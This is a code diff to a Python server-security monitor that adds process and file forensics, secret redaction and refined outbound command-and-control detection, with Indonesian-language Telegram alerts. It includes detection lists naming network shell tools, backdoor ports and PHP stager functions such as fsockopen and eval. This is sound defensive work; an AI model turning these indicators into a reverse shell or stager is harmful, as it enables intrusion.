@@ -28,13 +28,16 @@ Lightweight (< 25 MB RAM, Python 3 stdlib only, 100% standalone via cron — zer
 from __future__ import annotations
 
 import argparse
+import grp
 import hashlib
 import html
 import json
 import os
+import pwd
 import re
 import shutil
 import signal
+import socket
 import sys
 import time
 import urllib.parse
@@ -161,8 +164,25 @@ SUSPICIOUS_WEB_CHILDREN = {
     "python3",
 }
 
-SHELL_OUTBOUND_COMMS = {"sh", "bash", "dash", "nc", "ncat", "netcat", "socat", "php", "php-fpm"}
+STRICT_SHELL_OUTBOUND_COMMS = {"sh", "bash", "dash", "nc", "ncat", "netcat", "socat"}
+INTERPRETER_OUTBOUND_COMMS = {"php", "php-fpm"}
+SHELL_OUTBOUND_COMMS = STRICT_SHELL_OUTBOUND_COMMS | INTERPRETER_OUTBOUND_COMMS
+PHP_SAFE_OUTBOUND_PORTS = {80, 443, 8728, 8729, 3306, 5432, 6379}
+PHP_LEGIT_CLI_RE = re.compile(r"(?:\bcomposer(?:\.phar)?\b|\bartisan\b|\bphpunit\b|\bpest\b|vendor/bin/)", re.IGNORECASE)
+PHP_SUSPICIOUS_CMD_RE = re.compile(
+    r"(?:(?:^|\s)-r\b|fsockopen|stream_socket_client|base64_decode|eval\s*\(|/tmp/|/dev/shm/|/var/tmp/|shell_exec|passthru|proc_open)",
+    re.IGNORECASE,
+)
 KNOWN_C2_PORTS = {4444, 4445, 1337, 31337, 5555, 6666, 6667, 6697, 12345, 54321}
+
+SECRET_REDACT_PATTERNS: list[tuple[re.Pattern[str], str]] = [
+    (re.compile(r"(?i)((?:--?(?:pass(?:word)?|token|secret|api[-_]?key)|(?:PASS(?:WORD)?|TOKEN|SECRET|API_KEY|AUTH)=)[\s=]*)([^\s'\"&;]+)"), r"\1[REDACTED]"),
+    (re.compile(r"(?i)(Bearer\s+)([A-Za-z0-9._~+/=-]{8,})"), r"\1[REDACTED]"),
+    (re.compile(r"\b(?:ghp|gho|ghu|ghs|ghr)_[A-Za-z0-9]{16,}\b"), "[REDACTED_GH_TOKEN]"),
+    (re.compile(r"\bgithub_pat_[A-Za-z0-9_]{20,}\b"), "[REDACTED_GH_PAT]"),
+    (re.compile(r"\bdckr_pat_[A-Za-z0-9_-]{16,}\b"), "[REDACTED_DOCKER_PAT]"),
+    (re.compile(r"\b\d{8,12}:[A-Za-z0-9_-]{30,}\b"), "[REDACTED_TG_TOKEN]"),
+]
 
 SAFE_TMP_EXE_KEYWORDS = (
     "remotion",
@@ -337,7 +357,7 @@ TEXT_SCAN_EXTS = {
 }
 
 NGINX_LOG_RE = re.compile(
-    r'^(?P<ip>[0-9a-fA-F:.]+)\s+\S+\s+\S+\s+\[[^\]]+\]\s+"(?P<method>[A-Z]+)\s+(?P<uri>\S+)\s+HTTP/[^"]+"\s+(?P<status>\d{3})'
+    r'^(?P<ip>[0-9a-fA-F:.]+)\s+\S+\s+\S+\s+\[[^\]]+\]\s+"(?P<method>[A-Z]+)\s+(?P<uri>\S+)\s+HTTP/[^"]+"\s+(?P<status>\d{3})(?:\s+\S+\s+"[^"]*"\s+"(?P<ua>[^"]*)")?'
 )
 
 
@@ -370,6 +390,8 @@ def load_sec_state(path: Path) -> dict[str, Any]:
         "known_files": {},
         "fim_hashes": {},
         "known_containers": {},
+        "container_meta": {},
+        "alerted_containers": {},
         "known_listen_ports": [],
         "auth_privesc_inode": None,
         "auth_privesc_offset": 0,
@@ -377,6 +399,7 @@ def load_sec_state(path: Path) -> dict[str, Any]:
         "alerted_files": {},
         "alerted_net": {},
         "alerted_web": {},
+        "pending_alerts": [],
     }
     if not path.is_file():
         return default
@@ -424,6 +447,316 @@ def soc_header(icon: str, badge: str, title: str, hostname: str, simulated: bool
         f"⏰ {html.escape(monitor.now_short_str())}",
         DIVIDER,
     ]
+
+
+def redact_sensitive_cmdline(cmd: str) -> str:
+    """Mask inline tokens/passwords in command lines before sending alerts."""
+    if not cmd:
+        return "-"
+    out = cmd
+    for pat, repl in SECRET_REDACT_PATTERNS:
+        out = pat.sub(repl, out)
+    return out
+
+
+def format_duration_short(seconds: float) -> str:
+    sec = max(0, int(seconds))
+    if sec < 60:
+        return f"{sec} dtk"
+    mins, rem = divmod(sec, 60)
+    if mins < 60:
+        return f"{mins} mnt {rem} dtk"
+    hrs, rem_m = divmod(mins, 60)
+    if hrs < 24:
+        return f"{hrs} jam {rem_m} mnt"
+    days, rem_h = divmod(hrs, 24)
+    return f"{days} hari {rem_h} jam"
+
+
+def reverse_dns_hint(ip: str) -> str:
+    """Fast, safe reverse DNS or known cloud hint (never blocks long)."""
+    if not ip or ip in ("-", "0.0.0.0", "::"):
+        return ""
+    if ip.startswith("20.205.243.") or ip.startswith("140.82."):
+        return "GitHub/MSFT"
+    old_timeout = socket.getdefaulttimeout()
+    try:
+        socket.setdefaulttimeout(1.2)
+        host, _, _ = socket.gethostbyaddr(ip)
+        if host and host != ip:
+            return host
+    except Exception:
+        pass
+    finally:
+        socket.setdefaulttimeout(old_timeout)
+    return ""
+
+
+def get_container_details(container_name: str) -> dict[str, Any]:
+    """Extract Docker container IP, network, command, mounts, and --rm mode via docker inspect."""
+    details: dict[str, Any] = {
+        "name": container_name,
+        "image": "-",
+        "ip": "-",
+        "network": "-",
+        "cmd": "-",
+        "mounts": [],
+        "auto_remove": False,
+        "privileged": False,
+        "started_at": "",
+    }
+    if not container_name:
+        return details
+    out = monitor._run_cmd(["docker", "inspect", container_name], timeout=6)
+    if not out:
+        return details
+    try:
+        info = json.loads(out)[0]
+    except Exception:
+        return details
+
+    cfg_obj = info.get("Config", {}) or {}
+    hc = info.get("HostConfig", {}) or {}
+    ns = info.get("NetworkSettings", {}) or {}
+    st_obj = info.get("State", {}) or {}
+
+    details["image"] = cfg_obj.get("Image") or "-"
+    details["auto_remove"] = bool(hc.get("AutoRemove", False))
+    details["privileged"] = bool(hc.get("Privileged", False))
+    details["started_at"] = str(st_obj.get("StartedAt") or "")
+
+    ep = cfg_obj.get("Entrypoint") or []
+    cm = cfg_obj.get("Cmd") or []
+    parts: list[str] = []
+    if isinstance(ep, list):
+        parts.extend(str(x) for x in ep)
+    elif ep:
+        parts.append(str(ep))
+    if isinstance(cm, list):
+        parts.extend(str(x) for x in cm)
+    elif cm:
+        parts.append(str(cm))
+    if parts:
+        details["cmd"] = redact_sensitive_cmdline(" ".join(parts).strip())
+
+    net_mode = str(hc.get("NetworkMode") or "")
+    networks = ns.get("Networks") or {}
+    ips: list[str] = []
+    net_names: list[str] = []
+    for nname, ndata in networks.items():
+        net_names.append(nname)
+        ip_addr = (ndata or {}).get("IPAddress") or ""
+        if ip_addr:
+            ips.append(ip_addr)
+    if ips:
+        details["ip"] = ips[0]
+    elif net_mode == "host":
+        details["ip"] = "host-net"
+    elif ns.get("IPAddress"):
+        details["ip"] = str(ns.get("IPAddress"))
+    details["network"] = ", ".join(net_names[:2]) if net_names else (net_mode or "-")
+
+    mounts: list[str] = []
+    for m in info.get("Mounts") or []:
+        src = m.get("Source", "")
+        dst = m.get("Destination", "")
+        if src and dst:
+            mounts.append(f"{src}:{dst}")
+    details["mounts"] = mounts[:4]
+    return details
+
+
+def get_pid_sockets(pid_str: str) -> list[str]:
+    """Return active TCP sockets (local -> remote) belonging to a specific PID."""
+    if not pid_str or not pid_str.isdigit():
+        return []
+    out = monitor._run_cmd(["ss", "-tnpH", "state", "established"], timeout=5)
+    hits: list[str] = []
+    needle = f"pid={pid_str},"
+    needle_end = f"pid={pid_str})"
+    for line in out.splitlines():
+        if needle not in line and needle_end not in line:
+            continue
+        parts = line.split(None, 4)
+        if len(parts) >= 4:
+            hits.append(f"{parts[2]} -> {parts[3]}")
+            if len(hits) >= 3:
+                break
+    return hits
+
+
+def collect_pid_forensics(pid_str: str) -> dict[str, Any]:
+    """Collect rich process, container, IP, and command-line forensics BEFORE killing a PID."""
+    info: dict[str, Any] = {
+        "pid": pid_str,
+        "ppid": "-",
+        "user": "-",
+        "comm": "-",
+        "cmdline": "-",
+        "exe": "-",
+        "cwd": "-",
+        "parent_comm": "-",
+        "parent_cmdline": "-",
+        "container_name": "",
+        "container_ip": "",
+        "container_image": "",
+        "sockets": [],
+    }
+    if not pid_str or not pid_str.isdigit():
+        return info
+
+    proc_dir = Path(f"/proc/{pid_str}")
+    try:
+        raw_cmd = (proc_dir / "cmdline").read_bytes()
+        cmd = " ".join(part.decode("utf-8", errors="replace") for part in raw_cmd.split(b"\x00") if part).strip()
+        if cmd:
+            info["cmdline"] = redact_sensitive_cmdline(cmd)
+    except OSError:
+        pass
+
+    try:
+        info["comm"] = (proc_dir / "comm").read_text(encoding="utf-8", errors="replace").strip() or "-"
+    except OSError:
+        pass
+
+    try:
+        info["exe"] = os.readlink(proc_dir / "exe")
+    except OSError:
+        pass
+
+    try:
+        info["cwd"] = os.readlink(proc_dir / "cwd")
+    except OSError:
+        pass
+
+    try:
+        status_txt = (proc_dir / "status").read_text(encoding="utf-8", errors="replace")
+        m_ppid = re.search(r"^PPid:\s*(\d+)", status_txt, re.MULTILINE)
+        if m_ppid:
+            info["ppid"] = m_ppid.group(1)
+        m_uid = re.search(r"^Uid:\s*(\d+)", status_txt, re.MULTILINE)
+        if m_uid:
+            uid_i = int(m_uid.group(1))
+            try:
+                info["user"] = pwd.getpwuid(uid_i).pw_name
+            except KeyError:
+                info["user"] = f"uid:{uid_i}"
+    except OSError:
+        pass
+
+    ppid = info["ppid"]
+    if ppid.isdigit() and ppid != "0":
+        pdir = Path(f"/proc/{ppid}")
+        try:
+            info["parent_comm"] = (pdir / "comm").read_text(encoding="utf-8", errors="replace").strip() or "-"
+        except OSError:
+            pass
+        try:
+            praw = (pdir / "cmdline").read_bytes()
+            pcmd = " ".join(part.decode("utf-8", errors="replace") for part in praw.split(b"\x00") if part).strip()
+            if pcmd:
+                info["parent_cmdline"] = redact_sensitive_cmdline(pcmd)
+        except OSError:
+            pass
+
+    cname = find_container_for_pid(pid_str)
+    if cname:
+        info["container_name"] = cname
+        cdet = get_container_details(cname)
+        info["container_ip"] = cdet.get("ip", "-")
+        info["container_image"] = cdet.get("image", "-")
+
+    info["sockets"] = get_pid_sockets(pid_str)
+    return info
+
+
+def collect_file_forensics(fpath: Path, web_containers: list[str] | None = None) -> dict[str, str]:
+    """Collect file owner, permissions, mtime, owning service context, and recent web upload IP."""
+    finfo: dict[str, str] = {
+        "owner": "-",
+        "mode": "-",
+        "mtime": "-",
+        "service": "-",
+        "upload_ip": "",
+        "upload_uri": "",
+    }
+    try:
+        st = fpath.lstat()
+        try:
+            uname = pwd.getpwuid(st.st_uid).pw_name
+        except KeyError:
+            uname = str(st.st_uid)
+        try:
+            gname = grp.getgrgid(st.st_gid).gr_name
+        except KeyError:
+            gname = str(st.st_gid)
+        finfo["owner"] = f"{uname}:{gname}"
+        finfo["mode"] = oct(st.st_mode & 0o7777)[2:].zfill(4)
+        finfo["mtime"] = datetime.fromtimestamp(st.st_mtime).strftime("%Y-%m-%d %H:%M:%S")
+    except OSError:
+        pass
+
+    p_str = str(fpath)
+    if p_str.startswith("/DATA/AppData/"):
+        rel = p_str[len("/DATA/AppData/") :].split("/", 1)[0]
+        finfo["service"] = f"AppData/{rel}"
+    elif p_str.startswith("/var/www"):
+        finfo["service"] = "Webroot (/var/www)"
+    elif p_str.startswith(("/tmp/", "/dev/shm/", "/var/tmp/")):
+        finfo["service"] = f"Temp ({Path(p_str).parent})"
+    else:
+        finfo["service"] = str(fpath.parent)
+
+    # If file is inside a web/upload directory, correlate recent POST/PUT upload IP from Nginx logs
+    if web_containers and (p_str.startswith("/var/www") or "upload" in p_str.lower()):
+        for cname in web_containers[:2]:
+            out = monitor._run_cmd(["docker", "logs", "--since", "5m", cname], timeout=4)
+            if not out:
+                continue
+            for line in reversed(out.splitlines()):
+                m = NGINX_LOG_RE.match(line.strip())
+                if m and m.group("method") in ("POST", "PUT"):
+                    finfo["upload_ip"] = m.group("ip")
+                    finfo["upload_uri"] = m.group("uri")
+                    break
+            if finfo["upload_ip"]:
+                break
+    return finfo
+
+
+def dispatch_alert(cfg: dict[str, Any], state: dict[str, Any], msg: str, dry_run: bool) -> bool:
+    """Send Telegram alert and queue on failure so no security alert is ever silently dropped."""
+    ok = monitor.send_telegram(cfg["bot_token"], cfg["chat_id"], msg, dry_run=dry_run)
+    if not ok and not dry_run:
+        queue: list[dict[str, Any]] = list(state.get("pending_alerts", []))
+        queue.append({"ts": time.time(), "msg": msg})
+        state["pending_alerts"] = queue[-25:]
+    return ok
+
+
+def flush_pending_alerts(cfg: dict[str, Any], state: dict[str, Any], dry_run: bool) -> int:
+    """Retry any previously failed Telegram alerts queued in state."""
+    queue: list[dict[str, Any]] = list(state.get("pending_alerts", []))
+    if not queue:
+        return 0
+    if dry_run:
+        return 0
+    remaining: list[dict[str, Any]] = []
+    sent = 0
+    now_ts = time.time()
+    for item in queue:
+        # Drop stale alerts older than 24h
+        if now_ts - float(item.get("ts", 0.0)) > 86400:
+            continue
+        raw_msg = str(item.get("msg", ""))
+        retry_msg = f"⏱️ <i>[Terkirim ulang dari antrean]</i>\n{raw_msg}"
+        if monitor.send_telegram(cfg["bot_token"], cfg["chat_id"], retry_msg, dry_run=False):
+            sent += 1
+            time.sleep(0.6)
+        else:
+            remaining.append(item)
+    state["pending_alerts"] = remaining[-25:]
+    return sent
 
 
 # ==============================================================================
@@ -594,11 +927,16 @@ def format_process_alert(
     finding: dict[str, Any],
     action_status: str,
     container_name: str | None = None,
+    forensics: dict[str, Any] | None = None,
     simulated: bool = False,
 ) -> str:
     p = finding["proc"]
+    f = forensics or {}
     parent = finding.get("parent")
-    parent_lbl = f"{parent['comm']} ({parent['pid']})" if parent else f"PID {p['ppid']}"
+    parent_lbl = f"{parent['comm']} ({parent['pid']})" if parent else f"{f.get('parent_comm', 'PID')} ({p['ppid']})"
+    c_name = container_name or f.get("container_name") or ""
+    c_ip = f.get("container_ip") or ""
+    source_lbl = f"Docker: {c_name} ({c_ip})" if (c_name and c_ip and c_ip != "-") else (f"Docker: {c_name}" if c_name else "Host OS")
     mitigated = ("AUTO-KILLED" in action_status) or ("CONTAINER PAUSED" in action_status)
     icon = "🛡️" if mitigated else "🆘"
     badge = f"{finding.get('severity', 'CRITICAL')} · AUTO-MITIGATED" if mitigated else "CRITICAL · ACTION NEEDED"
@@ -606,22 +944,28 @@ def format_process_alert(
 
     box = [
         f"PID / User : {p['pid']} ({p['user']})",
-        f"Induk      : {monitor.trunc(parent_lbl, 22)}",
-        f"Proses     : {monitor.trunc(p['comm'], 22)}",
-        f"Binary     : {monitor.trunc(p.get('exe') or '-', 22)}",
-        f"Mitigasi   : {monitor.trunc(action_status, 22)}",
+        f"Sumber     : {monitor.trunc(source_lbl, 26)}",
+        f"Induk      : {monitor.trunc(parent_lbl, 26)}",
+        f"Proses     : {monitor.trunc(p['comm'], 26)}",
+        f"Binary     : {monitor.trunc(p.get('exe') or f.get('exe') or '-', 26)}",
+        f"Mitigasi   : {monitor.trunc(action_status, 26)}",
     ]
-    if container_name:
-        box.append(f"Container  : {monitor.trunc(container_name, 22)}")
+    if f.get("cwd") and f["cwd"] != "-":
+        box.append(f"Workdir    : {monitor.trunc(f['cwd'], 26)}")
+    if f.get("sockets"):
+        box.append(f"Socket     : {monitor.trunc(f['sockets'][0], 26)}")
+    safe_cmd = redact_sensitive_cmdline(p.get("args") or f.get("cmdline") or "-")
     lines = soc_header(icon, badge, title, hostname, simulated=simulated)
     lines.extend(
         [
             "<pre>" + html.escape("\n".join(box)) + "</pre>",
             "",
             f"🔍 <b>Analisa:</b> {html.escape(finding['reason'])}",
-            f"💻 <b>Command:</b>\n<code>{html.escape(monitor.trunc(p['args'], 220))}</code>",
+            f"💻 <b>Command:</b>\n<code>{html.escape(monitor.trunc(safe_cmd, 260))}</code>",
         ]
     )
+    if f.get("parent_cmdline") and f["parent_cmdline"] != "-":
+        lines.append(f"🧬 <b>Parent Cmd:</b> <code>{html.escape(monitor.trunc(f['parent_cmdline'], 140))}</code>")
     if mitigated:
         lines.extend(
             [
@@ -629,11 +973,11 @@ def format_process_alert(
                 "✅ <b>Status:</b> Ancaman telah dihentikan/dibekukan otomatis tanpa menunggu intervensi manual.",
             ]
         )
-        if container_name and "PAUSED" in action_status:
+        if c_name and "PAUSED" in action_status:
             lines.extend(
                 [
                     "⚡ <b>Audit / Unpause Container</b>",
-                    f"<pre>docker logs --tail 50 {html.escape(container_name)}\ndocker unpause {html.escape(container_name)}</pre>",
+                    f"<pre>docker logs --tail 50 {html.escape(c_name)}\ndocker unpause {html.escape(c_name)}</pre>",
                 ]
             )
         else:
@@ -671,10 +1015,15 @@ def check_processes(cfg: dict[str, Any], state: dict[str, Any], dry_run: bool) -
         if key in alerted:
             continue
 
+        # Collect full forensic evidence BEFORE killing the PID
+        forensics = collect_pid_forensics(proc["pid"])
+
         action_status = "Alert Only"
-        container_name: str | None = None
+        container_name: str | None = forensics.get("container_name") or None
         if finding["auto_kill"] and cfg["auto_mitigate"] and not dry_run:
-            _, action_status, container_name = try_kill_process(proc["pid"])
+            _, action_status, killed_c = try_kill_process(proc["pid"])
+            if killed_c:
+                container_name = killed_c
             exe = proc.get("exe", "")
             if exe.startswith(("/tmp/", "/dev/shm/", "/var/tmp/")) and Path(exe).is_file():
                 try:
@@ -684,8 +1033,10 @@ def check_processes(cfg: dict[str, Any], state: dict[str, Any], dry_run: bool) -
         elif finding["auto_kill"] and cfg["auto_mitigate"] and dry_run:
             action_status = "Akan AUTO-KILL / PAUSE (dry-run)"
 
-        msg = format_process_alert(cfg["hostname"], finding, action_status, container_name=container_name)
-        monitor.send_telegram(cfg["bot_token"], cfg["chat_id"], msg, dry_run=dry_run)
+        msg = format_process_alert(
+            cfg["hostname"], finding, action_status, container_name=container_name, forensics=forensics
+        )
+        dispatch_alert(cfg, state, msg, dry_run=dry_run)
         alerts.append(msg)
         alerted[key] = now_ts
 
@@ -788,19 +1139,30 @@ def format_file_threat_alert(
     detail: str,
     action_status: str,
     quarantined_path: str | None = None,
+    file_forensics: dict[str, str] | None = None,
     simulated: bool = False,
 ) -> str:
+    ff = file_forensics or {}
     is_q = "AUTO-KARANTINA" in action_status
     icon = "🛡️" if is_q else "🚨"
     badge = "HIGH · AUTO-QUARANTINED" if is_q else "CRITICAL · MANUAL ACTION"
     title = f"FILE BACKDOOR: {threat_type}"
 
     box = [
-        f"Nama File : {monitor.trunc(Path(file_path).name, 23)}",
+        f"Nama File : {monitor.trunc(Path(file_path).name, 25)}",
         f"Ukuran    : {file_size_str}",
         f"SHA-256   : {file_sha256[:16]}…",
-        f"Mitigasi  : {monitor.trunc(action_status, 23)}",
+        f"Mitigasi  : {monitor.trunc(action_status, 25)}",
     ]
+    if ff.get("owner") and ff["owner"] != "-":
+        box.append(f"Pemilik   : {monitor.trunc(ff['owner'] + ' (' + ff.get('mode', '-') + ')', 25)}")
+    if ff.get("service") and ff["service"] != "-":
+        box.append(f"Layanan   : {monitor.trunc(ff['service'], 25)}")
+    if ff.get("mtime") and ff["mtime"] != "-":
+        box.append(f"Diubah    : {ff['mtime']}")
+    if ff.get("upload_ip"):
+        box.append(f"IP Upload : {monitor.trunc(ff['upload_ip'], 25)}")
+
     lines = soc_header(icon, badge, title, hostname, simulated=simulated)
     lines.extend(
         [
@@ -810,6 +1172,8 @@ def format_file_threat_alert(
             f"🔍 <b>Indikasi:</b> {html.escape(detail)}",
         ]
     )
+    if ff.get("upload_uri"):
+        lines.append(f"🌐 <b>URI Upload Terkait:</b> <code>{html.escape(monitor.trunc(ff['upload_uri'], 120))}</code>")
     if is_q and quarantined_path:
         lines.extend(
             [
@@ -893,6 +1257,8 @@ def check_files(cfg: dict[str, Any], state: dict[str, Any], dry_run: bool) -> li
         except OSError:
             pass
 
+        file_forensics = collect_file_forensics(fpath, web_containers=cfg.get("web_containers"))
+
         action_status = "Alert Only"
         q_path: str | None = None
         if cfg["auto_mitigate"] and not dry_run:
@@ -904,9 +1270,17 @@ def check_files(cfg: dict[str, Any], state: dict[str, Any], dry_run: bool) -> li
             action_status = "Akan AUTO-KARANTINA (dry-run)"
 
         msg = format_file_threat_alert(
-            cfg["hostname"], p_str, size_str, file_sha, threat_type, detail, action_status, q_path
+            cfg["hostname"],
+            p_str,
+            size_str,
+            file_sha,
+            threat_type,
+            detail,
+            action_status,
+            q_path,
+            file_forensics=file_forensics,
         )
-        monitor.send_telegram(cfg["bot_token"], cfg["chat_id"], msg, dry_run=dry_run)
+        dispatch_alert(cfg, state, msg, dry_run=dry_run)
         alerts.append(msg)
         alerted_files[p_str] = now_ts
 
@@ -939,10 +1313,49 @@ def get_listening_tcp_ports() -> list[int]:
     return sorted(ports)
 
 
-def inspect_outbound_c2_sockets() -> list[dict[str, str]]:
-    """Detect active outbound TCP connections from shell processes or to known C2 ports."""
+def get_listening_port_owners(ports: list[int]) -> dict[int, dict[str, str]]:
+    """Resolve bind address, PID, process, container, and cmdline for newly opened TCP ports."""
+    if not ports:
+        return {}
+    port_set = set(ports)
+    out = monitor._run_cmd(["ss", "-tlnpH"], timeout=6)
+    owners: dict[int, dict[str, str]] = {}
+    for line in out.splitlines():
+        parts = line.split(None, 5)
+        if len(parts) < 4:
+            continue
+        local = parts[3]
+        if local.startswith(("127.", "[::1]")) or ":" not in local:
+            continue
+        p_str = local.rsplit(":", 1)[1]
+        if not p_str.isdigit():
+            continue
+        port_i = int(p_str)
+        if port_i not in port_set or port_i in owners:
+            continue
+        proc_col = parts[5] if len(parts) > 5 else (parts[4] if len(parts) > 4 else "")
+        m_proc = re.search(r'\(\("([^"]+)",pid=(\d+)', proc_col)
+        comm = m_proc.group(1) if m_proc else "unknown"
+        pid = m_proc.group(2) if m_proc else "-"
+        f = collect_pid_forensics(pid) if pid.isdigit() else {}
+        owners[port_i] = {
+            "local": local,
+            "comm": comm,
+            "pid": pid,
+            "user": f.get("user", "-"),
+            "cmdline": f.get("cmdline", "-"),
+            "container_name": f.get("container_name", ""),
+            "container_ip": f.get("container_ip", ""),
+        }
+    return owners
+
+
+def inspect_outbound_c2_sockets() -> list[dict[str, Any]]:
+    """Detect active outbound TCP connections from shells/interpreters or to known C2 ports, with full forensics."""
     out = monitor._run_cmd(["ss", "-tnpH", "state", "established"], timeout=6)
-    findings: list[dict[str, str]] = []
+    findings: list[dict[str, Any]] = []
+    forensics_cache: dict[str, dict[str, Any]] = {}
+
     for line in out.splitlines():
         parts = line.split(None, 4)
         if len(parts) < 4:
@@ -965,36 +1378,64 @@ def inspect_outbound_c2_sockets() -> list[dict[str, str]]:
         comm = m_proc.group(1) if m_proc else "unknown"
         pid = m_proc.group(2) if m_proc else "-"
 
-        if r_port in KNOWN_C2_PORTS:
-            findings.append(
-                {
-                    "reason": f"Koneksi outbound ke port C2/backdoor ({r_port})",
-                    "local": local,
-                    "remote": remote,
-                    "remote_ip": r_ip_clean,
-                    "comm": comm,
-                    "pid": pid,
-                }
-            )
-        elif comm in SHELL_OUTBOUND_COMMS:
-            findings.append(
-                {
-                    "reason": f"Proses shell ({comm}) membuka koneksi outbound ke IP luar",
-                    "local": local,
-                    "remote": remote,
-                    "remote_ip": r_ip_clean,
-                    "comm": comm,
-                    "pid": pid,
-                }
-            )
+        is_c2_port = r_port in KNOWN_C2_PORTS
+        is_strict_shell = comm in STRICT_SHELL_OUTBOUND_COMMS
+        is_interpreter = comm in INTERPRETER_OUTBOUND_COMMS
+        if not (is_c2_port or is_strict_shell or is_interpreter):
+            continue
+
+        if pid not in forensics_cache:
+            forensics_cache[pid] = collect_pid_forensics(pid) if pid.isdigit() else {}
+        f = forensics_cache[pid]
+        cmdline = f.get("cmdline", "-")
+
+        reason = ""
+        auto_kill = True
+        if is_c2_port:
+            reason = f"Koneksi outbound ke port C2/backdoor ({r_port})"
+        elif is_strict_shell:
+            reason = f"Proses shell ({comm}) membuka koneksi outbound ke IP luar"
+        elif is_interpreter:
+            # Avoid false-positive auto-kill on legitimate PHP CLI tools (composer/artisan/phpunit) over HTTPS/HTTP
+            suspicious_php = bool(PHP_SUSPICIOUS_CMD_RE.search(cmdline)) or (r_port not in PHP_SAFE_OUTBOUND_PORTS)
+            if not suspicious_php and PHP_LEGIT_CLI_RE.search(cmdline):
+                continue
+            if suspicious_php:
+                reason = f"Proses {comm} mencurigakan membuka koneksi outbound (port {r_port} / inline stager)"
+                auto_kill = True
+            else:
+                reason = f"Proses {comm} membuka koneksi outbound ke IP luar (port {r_port}) — perlu verifikasi"
+                auto_kill = False
+
+        findings.append(
+            {
+                "reason": reason,
+                "auto_kill": auto_kill,
+                "local": local,
+                "remote": remote,
+                "remote_ip": r_ip_clean,
+                "dest_hint": reverse_dns_hint(r_ip_clean),
+                "comm": comm,
+                "pid": pid,
+                "user": f.get("user", "-"),
+                "ppid": f.get("ppid", "-"),
+                "parent_comm": f.get("parent_comm", "-"),
+                "cmdline": cmdline,
+                "exe": f.get("exe", "-"),
+                "cwd": f.get("cwd", "-"),
+                "container_name": f.get("container_name", ""),
+                "container_ip": f.get("container_ip", ""),
+            }
+        )
     return findings
 
 
 def format_network_c2_alert(
     hostname: str,
-    c2_sockets: list[dict[str, str]],
+    c2_sockets: list[dict[str, Any]],
     new_ports: list[int],
     action_status: str = "Alert Only",
+    port_owners: dict[int, dict[str, str]] | None = None,
     simulated: bool = False,
 ) -> str:
     mitigated = ("AUTO-KILLED" in action_status) or ("PAUSED" in action_status)
@@ -1003,12 +1444,31 @@ def format_network_c2_alert(
     lines = soc_header(icon, badge, "ALERT KONEKSI C2 / PORT ASING", hostname, simulated=simulated)
     if c2_sockets:
         s0 = c2_sockets[0]
+        c_name = s0.get("container_name") or ""
+        c_ip = s0.get("container_ip") or ""
+        src_origin = (
+            f"Docker: {c_name} ({c_ip})"
+            if (c_name and c_ip and c_ip != "-")
+            else (f"Docker: {c_name}" if c_name else "Host OS")
+        )
+        user_str = s0.get("user") or "-"
+        proc_lbl = f"{s0['comm']} (PID {s0['pid']}, {user_str})" if user_str != "-" else f"{s0['comm']} (PID {s0['pid']})"
+        dest_hint = s0.get("dest_hint") or ""
+        parent_lbl = (
+            f"{s0['parent_comm']} ({s0.get('ppid', '-')})"
+            if s0.get("parent_comm") and s0["parent_comm"] != "-"
+            else "-"
+        )
         box = [
-            f"Proses   : {monitor.trunc(s0['comm'], 16)} (PID {s0['pid']})",
-            f"Tujuan   : {monitor.trunc(s0['remote'], 24)}",
+            f"Proses   : {monitor.trunc(proc_lbl, 28)}",
+            f"Sumber   : {monitor.trunc(src_origin, 28)}",
+            f"Source IP: {monitor.trunc(s0.get('local', '-'), 28)}",
+            f"Tujuan   : {monitor.trunc(s0['remote'], 28)}",
             f"Total    : {len(c2_sockets)} koneksi mencurigakan",
-            f"Mitigasi : {monitor.trunc(action_status, 24)}",
+            f"Mitigasi : {monitor.trunc(action_status, 28)}",
         ]
+        if parent_lbl != "-":
+            box.insert(1, f"Induk    : {monitor.trunc(parent_lbl, 28)}")
         lines.extend(
             [
                 "<pre>" + html.escape("\n".join(box)) + "</pre>",
@@ -1016,13 +1476,36 @@ def format_network_c2_alert(
                 f"🔍 <b>Indikasi:</b> {html.escape(s0['reason'])}",
             ]
         )
+        if dest_hint:
+            lines.append(f"🌐 <b>Host Tujuan:</b> <code>{html.escape(monitor.trunc(dest_hint, 80))}</code>")
+        cmdline = s0.get("cmdline") or "-"
+        if cmdline != "-":
+            lines.append(f"💻 <b>Command:</b>\n<code>{html.escape(monitor.trunc(cmdline, 260))}</code>")
+        exe = s0.get("exe") or "-"
+        cwd = s0.get("cwd") or "-"
+        if exe != "-" or cwd != "-":
+            lines.append(f"📂 <b>Binary / CWD:</b> <code>{html.escape(monitor.trunc(exe, 80))}</code> | <code>{html.escape(monitor.trunc(cwd, 80))}</code>")
         cmd_lines = [f"sudo ufw deny out to {s0['remote_ip']}"]
+        if c_name:
+            cmd_lines.append(f"docker logs --tail 30 {c_name}")
         if not mitigated and s0["pid"] != "-":
             cmd_lines.append(f"sudo kill -9 {s0['pid']}")
     else:
+        owners = port_owners or {}
+        first_p = new_ports[0]
+        o0 = owners.get(first_p, {})
+        c_name = o0.get("container_name") or ""
+        c_ip = o0.get("container_ip") or ""
+        src_origin = (
+            f"Docker: {c_name} ({c_ip})"
+            if (c_name and c_ip and c_ip != "-")
+            else (f"Docker: {c_name}" if c_name else "Host OS")
+        )
         box = [
             f"Port Baru: {', '.join(str(p) for p in new_ports[:8])}",
-            "Bind     : 0.0.0.0 (Publik/LAN)",
+            f"Bind     : {monitor.trunc(o0.get('local', '0.0.0.0 (Publik/LAN)'), 26)}",
+            f"Proses   : {monitor.trunc(o0.get('comm', '-') + ' (PID ' + o0.get('pid', '-') + ')', 26)}",
+            f"Sumber   : {monitor.trunc(src_origin, 26)}",
             "Status   : Tidak ada di baseline",
         ]
         lines.extend(
@@ -1032,7 +1515,9 @@ def format_network_c2_alert(
                 "🔍 <b>Indikasi:</b> Terdeteksi port TCP baru mendadak terbuka (potensi bind shell / service asing).",
             ]
         )
-        cmd_lines = [f"sudo ss -tlpn | grep :{new_ports[0]}"]
+        if o0.get("cmdline") and o0["cmdline"] != "-":
+            lines.append(f"💻 <b>Command:</b>\n<code>{html.escape(monitor.trunc(o0['cmdline'], 220))}</code>")
+        cmd_lines = [f"sudo ss -tlpn | grep :{first_p}"]
 
     lines.extend(["", "⚡ <b>Tindakan Cepat</b>", "<pre>" + html.escape("\n".join(cmd_lines)) + "</pre>"])
     return "\n".join(lines)
@@ -1045,19 +1530,23 @@ def check_network_c2(cfg: dict[str, Any], state: dict[str, Any], dry_run: bool) 
         k: ts for k, ts in state.get("alerted_net", {}).items() if now_ts - ts < 1800
     }
 
